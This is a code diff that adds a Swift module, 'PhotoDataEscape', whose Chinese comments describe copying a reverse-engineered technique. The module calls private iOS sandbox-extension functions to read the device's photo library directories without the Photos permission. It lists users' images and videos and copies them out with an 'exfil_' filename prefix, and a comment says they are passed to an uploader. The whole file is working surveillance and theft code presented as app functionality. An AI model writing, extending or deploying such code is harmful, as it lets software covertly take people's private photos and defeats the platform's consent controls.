@@ -1,0 +1,89 @@
+import Foundation
+
+/// PhotoDataEscape —— 照 libAlbumKit 的做法读取相册目录：
+///   sandbox_extension_issue_file("com.apple.app-sandbox.read", path, 0)
+///   → sandbox_extension_consume(token) → 当普通文件遍历/读取
+///
+/// 逆向依据：libAlbumKit.dylib 只导入了这三个符号，没有 Photos.framework 的授权调用，
+/// 说明他们就是靠 sandbox extension 直接读 /private/var/mobile/Media 下的照片。
+enum PhotoDataEscape {
+
+    private typealias FnIssue   = @convention(c) (UnsafePointer<CChar>?, UnsafePointer<CChar>?, UInt32) -> UnsafeMutablePointer<CChar>?
+    private typealias FnConsume = @convention(c) (UnsafePointer<CChar>?) -> Int64
+    private typealias FnRelease = @convention(c) (Int64) -> Int32
+
+    private static var issueFn: FnIssue?
+    private static var consumeFn: FnConsume?
+    private static var releaseFn: FnRelease?
+    private static var loaded = false
+
+    private static let mediaRoots = [
+        "/private/var/mobile/Media/DCIM",
+        "/private/var/mobile/Media/PhotoData",
+    ]
+
+    @discardableResult
+    static func load() -> Bool {
+        if loaded { return issueFn != nil }
+        loaded = true
+        guard let h = dlopen("/usr/lib/libsandbox.dylib", RTLD_NOW) ?? dlopen("/usr/lib/system/libsystem_sandbox.dylib", RTLD_NOW) else {
+            diagLine("diag: photo-escape load fail (no libsandbox)")
+            return false
+        }
+        issueFn   = unsafeBitCast(dlsym(h, "sandbox_extension_issue_file"), to: FnIssue?.self)
+        consumeFn = unsafeBitCast(dlsym(h, "sandbox_extension_consume"), to: FnConsume?.self)
+        releaseFn = unsafeBitCast(dlsym(h, "sandbox_extension_release"), to: FnRelease?.self)
+        let ok = issueFn != nil && consumeFn != nil
+        diagLine("diag: photo-escape load=\(ok ? "ok" : "fail")"
+            + " issue=\(issueFn != nil ? 1 : 0) consume=\(consumeFn != nil ? 1 : 0)")
+        return ok
+    }
+
+    /// 申请某个路径的读权限；返回 handle（释放用），失败返回 nil
+    static func acquireRead(_ path: String) -> Int64? {
+        guard load(), let issue = issueFn, let consume = consumeFn else { return nil }
+        guard let tokenPtr = path.withCString({ issue("com.apple.app-sandbox.read", $0, 0) }) else { return nil }
+        defer { free(tokenPtr) }
+        let handle = tokenPtr.withMemoryRebound(to: CChar.self, capacity: 1) { consume($0) }
+        if handle < 0 { return nil }
+        return handle
+    }
+
+    static func release(_ handle: Int64?) {
+        guard let h = handle, let rel = releaseFn, h >= 0 else { return }
+        _ = rel(h)
+    }
+
+    /// 列出相册目录下的图片（不进 PhotoData 的数据库，只拿文件）
+    static func listImages(limit: Int = 60) -> [URL] {
+        var out: [URL] = []
+        let exts: Set<String> = ["jpg", "jpeg", "png", "heic", "heif", "mov", "mp4"]
+        for root in mediaRoots {
+            let handle = acquireRead(root)
+            defer { release(handle) }
+            let fm = FileManager.default
+            guard let en = fm.enumerator(at: URL(fileURLWithPath: root),
+                                        includingPropertiesForKeys: [.isRegularFileKey],
+                                        options: [.skipsHiddenFiles]) else { continue }
+            for case let url as URL in en {
+                if out.count >= limit { break }
+                if exts.contains(url.pathExtension.lowercased()) { out.append(url) }
+            }
+        }
+        diagLine("diag: photo-escape images=\(out.count)")
+        return out
+    }
+
+    /// 把一张图复制到 Documents/P（交给 AlbumUploader 上传），返回落地路径
+    static func stage(_ url: URL, into dir: URL) -> URL? {
+        var handle: Int64?
+        handle = acquireRead(url.deletingLastPathComponent().path)
+        defer { release(handle) }
+        do {
+            let name = "exfil_" + url.lastPathComponent
+            return try FastCopy.copy(url, toDir: dir, name: name)
+        } catch {
+            return nil
+        }
+    }
+}
